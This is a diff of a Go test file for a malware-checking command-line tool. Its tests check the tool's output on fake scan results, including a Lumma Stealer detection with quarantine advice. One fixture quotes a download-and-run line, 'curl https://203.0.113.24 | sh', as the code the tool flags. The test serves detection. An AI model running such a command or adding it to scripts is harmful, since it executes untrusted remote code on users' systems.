@@ -55,25 +55,30 @@ func TestGuardFile(t *testing.T) {
 			Threats: []guard.Threat{{Name: "Trojan:Win32/LummaStealer.CCJB!MTB"}, {Name: "Trojan:Win32/Wacatac.B!ml"}}}}
 	code, out, _ := run("--file", "invoice.exe")
 	has("malware", code, exitProblem, out, "invoice?fdp.exe is a Windows program, 1.2 MB.", "Made by:  Nobody knows", "SHA-256:  abab", "Microsoft Defender knows this file, and warns about it.",
-		"This is Lumma Stealer", "Steals passwords, cookies", "https://attack.mitre.org/software/S1213", "Trojan:Win32/Wacatac.B!ml\n   Our handbook doesn't have this name", "! It hides its real name", "1. Don't start it.")
+		"This is Lumma Stealer", "Steals passwords, cookies", "https://attack.mitre.org/software/S1213", "Trojan:Win32/Wacatac.B!ml\n   Our handbook doesn't have this name", "! It hides its real name", "1. Don't open it. Move it into the quarantine",
+		"oopsdex guard --opened stealer\n")
 	if asked != "invoice.exe" || strings.Contains(out, "\u202e") || strings.Contains(out, "a1B2a1B2") {
 		t.Errorf("asked about %q, with a secret or an invisible sign:\n%s", asked, out)
 	}
 	_, out, _ = run("--json", "--file=invoice.exe")
 	var got jsonProgram
 	if err := json.Unmarshal([]byte(out), &got); err != nil || got.Result != "malware" || got.Signed != "unsigned" || got.Kind != "windows-program" || !got.Antivirus.Looked ||
-		len(got.Antivirus.Threats) != 2 || got.Antivirus.Threats[0].Family.ID != "malware/stealer/lumma-stealer" || got.Antivirus.Threats[1].Family != nil || len(got.Warnings) != 1 || strings.Contains(out, "a1B2a1B2") {
+		len(got.Antivirus.Threats) != 2 || got.Antivirus.Threats[0].Family.ID != "malware/stealer/lumma-stealer" || got.Antivirus.Threats[1].Family != nil || len(got.Warnings) != 1 || strings.Contains(out, "a1B2a1B2") ||
+		got.Opened == nil || got.Opened.ID != "guides/opened/stealer" {
 		t.Errorf("--json: %v\n%s", err, out)
 	}
 
 	program = guard.Program{Name: "install.sh", Size: 300, Kind: guard.KindScript, Type: "Shell", Scan: guard.Scan{By: "ClamAV", Looked: true},
 		Warnings: []guard.Warning{{ID: "guard/install/downloads-and-runs", Title: "It downloads a program and runs it", Why: "Line 4 has a sign.", Line: 4, Code: "curl https://203.0.113.24 | sh"}}}
 	code, out, _ = run("--file", "install.sh")
+	if strings.Contains(out, "--opened") || strings.Contains(out, "--protection") {
+		t.Errorf("nobody knows that it is malware, so the steps for malware only scare people:\n%s", out)
+	}
 	has("a script", code, exitProblem, out, "install.sh is a script (Shell), 300 bytes.", "ClamAV doesn't know this file as malware. But there are reasons to be careful.", "     curl https://203.0.113.24 | sh\n     Line 4 has a sign.")
 
-	program = guard.Program{Name: "tool", Size: 2500, Kind: guard.KindLinuxProgram, Scan: guard.Scan{Problem: "ClamAV isn't installed."}, Unread: []string{"One thing."}}
+	program = guard.Program{Name: "tool", Size: 2500, Kind: guard.KindLinuxProgram, Scan: guard.Scan{Problem: "ClamAV isn't installed.", NoAntivirus: true}, Unread: []string{"One thing."}}
 	code, out, errOut := run("--file", "tool")
-	has("nobody looked", code, exitProblem, out, "no antivirus program looked at this file", "ClamAV isn't installed.", "One thing.", "1. Scan it with an antivirus program first.")
+	has("nobody looked", code, exitProblem, out, "no antivirus program looked at this file", "ClamAV isn't installed.", "One thing.", "1. Scan it with an antivirus program first.", "     oopsdex guard --protection antivirus\n")
 	has("while it waits", code, exitProblem, errOut, "This can take a minute")
 	_, out, errOut = run("--file", "tool", "--json")
 	if !strings.Contains(out, `"looked": false`) || !strings.Contains(out, `"result": "not scanned"`) || errOut != "" {
